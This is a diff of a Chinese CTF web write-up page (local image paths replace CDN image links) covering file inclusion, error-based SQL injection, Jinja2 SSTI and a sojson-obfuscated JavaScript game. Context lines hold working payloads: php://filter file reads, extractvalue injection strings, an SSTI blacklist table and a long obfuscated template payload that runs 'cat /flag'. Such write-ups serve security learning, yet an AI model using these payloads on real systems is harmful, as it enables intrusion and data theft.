@@ -61,7 +61,7 @@
 <h2 id="s1">WEB</h2>
 <h3 id="s2">[NewStarCTF 2023 公开赛道]include 0。0</h3>
 <p>源码：</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793613833059-2e8dfe46-d24c-4890-812b-fb577940fb0b.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793613833059-2e8dfe46-d24c-4890-812b-fb577940fb0b.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../../assets/images/CTF2--26.11.2-web/001-8b3a7b2f96.png" title="点击看大图"><img src="../../assets/images/CTF2--26.11.2-web/001-8b3a7b2f96.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>get请求，过滤base和rot</p>
 <p>这里出题人的意思是把常见的编码给过滤了</p>
 <p>即base64</p>
@@ -72,50 +72,50 @@
 <p>UTF-8</p>
 <p>php://filter/read=convert.iconv.UTF-8.UCS-2BE/resource=flag.php</p>
 <p>解出flag</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793613833134-90a1c654-fcfc-4552-9dd9-107721f1c752.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793613833134-90a1c654-fcfc-4552-9dd9-107721f1c752.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../../assets/images/CTF2--26.11.2-web/002-f3226c83e4.png" title="点击看大图"><img src="../../assets/images/CTF2--26.11.2-web/002-f3226c83e4.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>CTF2{db048902-76fa-44ec-84f8-e88713aa429e}</p>
 <h3 id="s3">Ezsql</h3>
 <p>题目：</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793615819027-16b614b5-07d1-4053-bbd0-9dc092714397.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793615819027-16b614b5-07d1-4053-bbd0-9dc092714397.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../../assets/images/CTF2--26.11.2-web/003-4a62c9a7ac.png" title="点击看大图"><img src="../../assets/images/CTF2--26.11.2-web/003-4a62c9a7ac.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>只有一个入口，测试sql注入</p>
 <p>先尝试</p>
 <p>?username=1'&amp;password=1</p>
 <p>发现报错</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793615819015-bbd0826d-2f6e-498b-add4-4bd73530997b.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793615819015-bbd0826d-2f6e-498b-add4-4bd73530997b.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../../assets/images/CTF2--26.11.2-web/004-ef9e43f786.png" title="点击看大图"><img src="../../assets/images/CTF2--26.11.2-web/004-ef9e43f786.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>说明有注入点</p>
 <p>继续注入</p>
 <p>?username=-1' order by 4 --+&amp;password=1</p>
 <p>返回</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793615819114-5c00eff0-6c42-4a2c-bc02-63a65675d6e6.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793615819114-5c00eff0-6c42-4a2c-bc02-63a65675d6e6.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../../assets/images/CTF2--26.11.2-web/005-02d7c7380f.png" title="点击看大图"><img src="../../assets/images/CTF2--26.11.2-web/005-02d7c7380f.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>但是</p>
 <p>?username=-1' order by 3 --+&amp;password=1</p>
 <p>返回</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793615819162-69c054ed-09a6-4c8f-be1e-471469483239.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793615819162-69c054ed-09a6-4c8f-be1e-471469483239.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../../assets/images/CTF2--26.11.2-web/006-672ff5078d.png" title="点击看大图"><img src="../../assets/images/CTF2--26.11.2-web/006-672ff5078d.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>故可能不是联合注入</p>
 <p>但是存在报错，可以试试报错注入</p>
 <p>?username=1' and extractvalue(1,concat(0x7e,(select database())))--+&amp;password=1</p>
 <p>输出users</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793615819146-b153e00b-2334-4d28-8f9e-414ff0efa19b.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793615819146-b153e00b-2334-4d28-8f9e-414ff0efa19b.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../../assets/images/CTF2--26.11.2-web/007-89a2bd4b38.png" title="点击看大图"><img src="../../assets/images/CTF2--26.11.2-web/007-89a2bd4b38.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>查table name</p>
 <p>?username=1' and extractvalue(1,concat(0x7e,(select group_concat(table_name) from information_schema.tables where table_schema=database())))--+&amp;password=1</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793615819306-6924b454-e654-471b-af9a-c96aa21148e4.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793615819306-6924b454-e654-471b-af9a-c96aa21148e4.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../../assets/images/CTF2--26.11.2-web/008-101a7d86c7.png" title="点击看大图"><img src="../../assets/images/CTF2--26.11.2-web/008-101a7d86c7.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>查flag表的字段</p>
 <p>?id=1' and extractvalue(1,concat(0x7e,(select group_concat(column_name) from information_schema.columns where table_name='flag')))--+ &amp;password=1</p>
 <p>查flag</p>
 <p>?username=-1' and extractvalue(1,concat(0x7e,(select substring(flag,1,31) from flag limit 0,1)))--+&amp;password=1</p>
 <p>?username=-1' and extractvalue(1,concat(0x7e,(select substring(flag,32,31) from flag limit 0,1)))--+&amp;password=1</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793615819314-a375ba0d-041e-4ae7-ba8a-54fe7543ebfc.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793615819314-a375ba0d-041e-4ae7-ba8a-54fe7543ebfc.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793615819357-a764620f-1bf4-4720-a982-e94595fd89b3.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793615819357-a764620f-1bf4-4720-a982-e94595fd89b3.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../../assets/images/CTF2--26.11.2-web/009-fc580035db.png" title="点击看大图"><img src="../../assets/images/CTF2--26.11.2-web/009-fc580035db.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../../assets/images/CTF2--26.11.2-web/010-3321d23950.png" title="点击看大图"><img src="../../assets/images/CTF2--26.11.2-web/010-3321d23950.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>即<strong>CTF2{6c2b36de-19a0-4617-b480-8212e7462ca3}</strong></p>
 <h3 id="s4">EasySSTI</h3>
 <p>SSTL</p>
 <p>不会做</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793617887872-681b7269-ac4c-4b4e-8dc3-6e0a260f8bc5.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793617887872-681b7269-ac4c-4b4e-8dc3-6e0a260f8bc5.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../../assets/images/CTF2--26.11.2-web/011-5315861222.png" title="点击看大图"><img src="../../assets/images/CTF2--26.11.2-web/011-5315861222.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>在登录界面注入</p>
 <p>{{7*7}}</p>
 <p>返回49</p>
 <p>说明能执行代码</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793617887789-449d4a40-9da0-4496-83ee-bcac94b71924.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793617887789-449d4a40-9da0-4496-83ee-bcac94b71924.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../../assets/images/CTF2--26.11.2-web/012-0660ec29d8.png" title="点击看大图"><img src="../../assets/images/CTF2--26.11.2-web/012-0660ec29d8.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>看wp说过滤了很多内容</p>
 <table><thead><tr><th>.</th><th>{{config.items()}}</th><th>. in blacklist</th></tr></thead><tbody><tr><td>'</td><td>{{config['ENV']}}</td><td>' in blacklist</td></tr><tr><td>"</td><td>{{7*"7"}}</td><td>" in blacklist</td></tr><tr><td>_</td><td>{{lipsum.__globals__}}</td><td>_ in blacklist</td></tr><tr><td>空格</td><td>{{7 % 2}}</td><td>空格 in blacklist</td></tr><tr><td>[</td><td>{{7[0]}}</td><td>[ in blacklist</td></tr><tr><td>request</td><td>{{request}}</td><td>request in blacklist</td></tr><tr><td>class</td><td>{{7*7}}class</td><td>class in blacklist</td></tr><tr><td>globals</td><td>{{7*7}}globals</td><td>globals in blacklist</td></tr><tr><td>os</td><td>{{7*7}}os</td><td>os in blacklist</td></tr><tr><td>popen</td><td>{{7*7}}popen</td><td>popen in blacklist</td></tr><tr><td>read</td><td>{{7*7}}read</td><td>read in blacklist</td></tr><tr><td>system</td><td>{{7*7}}system</td><td>system in blacklist</td></tr><tr><td>eval</td><td>{{7*7}}eval</td><td>eval in blacklist</td></tr><tr><td>import</td><td>{{7*7}}import</td><td>import in blacklist</td></tr><tr><td>builtins</td><td>{{7*7}}builtins</td><td>builtins in blacklist</td></tr><tr><td>mro</td><td>{{7*7}}mro</td><td>mro in blacklist</td></tr><tr><td>form</td><td>{{7*7}}form</td><td>form in blacklist</td></tr></tbody></table>
 <p>常见的payload</p>
@@ -233,17 +233,17 @@ print(result.group(1).strip())</code></pre>
 {{((lipsum|attr((((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%95)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%95)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%103)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%108)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%111)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%98)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%97)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%108)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%115)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%95)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%95))|attr((((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%103)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%101)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%116))((((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%111)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%115)))|attr((((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%112)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%111)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%112)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%101)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%110))((((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%99)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%97)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%116)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%32)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%47)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%102)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%108)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%97)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%103))|attr((((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%114)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%101)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%97)~(((config|string|urlencode|list|first)~(lipsum|string|list|batch(5)|first|last))%100))())}}</code></pre>
 <h3 id="s13">[VNCTF2021]Ez_game</h3>
 <p>f12看源码</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793624127145-6dda45e7-0fbd-45ce-bfbd-2eff0c7a377a.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793624127145-6dda45e7-0fbd-45ce-bfbd-2eff0c7a377a.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../../assets/images/CTF2--26.11.2-web/013-bd0d3c8af0.png" title="点击看大图"><img src="../../assets/images/CTF2--26.11.2-web/013-bd0d3c8af0.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>右键打开game.js</p>
 <p>在中间发现奇怪的数据  </p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793624127035-7e78f4fb-8760-47a3-b2a6-d318c9241761.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793624127035-7e78f4fb-8760-47a3-b2a6-d318c9241761.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
+<p><a class="fig" href="../../assets/images/CTF2--26.11.2-web/014-acc747028a.png" title="点击看大图"><img src="../../assets/images/CTF2--26.11.2-web/014-acc747028a.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a></p>
 <p>看提示是sojson v4</p>
 <p>送去解密</p>
 <p><a href="https://ctf.bugku.com/tool/sojson4" target="_blank" rel="noopener">Sojson v4 解密 - Bugku CTF平台</a></p>
 <p>上下两边都要复制进去</p>
 <p>["\x66\x69\x6c\x74\x65\x72"]<a href="((['sojson.v4']+[]" target="_blank" rel="noopener">"\x63\x6f\x6e\x73\x74\x72\x75\x63\x74\x6f\x72"</a>["\x63\x6f\x6e\x73\x74\x72\x75\x63\x74\x6f\x72"]['\x66\x72\x6f\x6d\x43\x68\x61\x72\x43\x6f\x64\x65']<a href="null,"118h97x114w32l95m95N101x110O99d111B100……2q125U10D125p41P40A123E125S41"['\x73\x70\x6c\x69\x74'](/[a-zA-Z]{1,}/" target="_blank" rel="noopener">'\x61\x70\x70\x6c\x79'</a>)))</p>
 <p>flag就在解出来的文本里</p>
-<p><a class="fig" href="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793624127279-58ffcf0a-ce1f-46ff-8b3e-ccf8407cf171.png" title="点击看大图"><img src="https://cdn.nlark.com/yuque/0/2026/png/72015148/1793624127279-58ffcf0a-ce1f-46ff-8b3e-ccf8407cf171.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a>.flag{this_game_is_funny!}</p>
+<p><a class="fig" href="../../assets/images/CTF2--26.11.2-web/015-32d02cce16.png" title="点击看大图"><img src="../../assets/images/CTF2--26.11.2-web/015-32d02cce16.png" alt="" loading="lazy" onerror="this.parentNode.classList.add('broken');this.remove()"></a>.flag{this_game_is_funny!}</p>
       </div>
 
       <div class="post-tags">
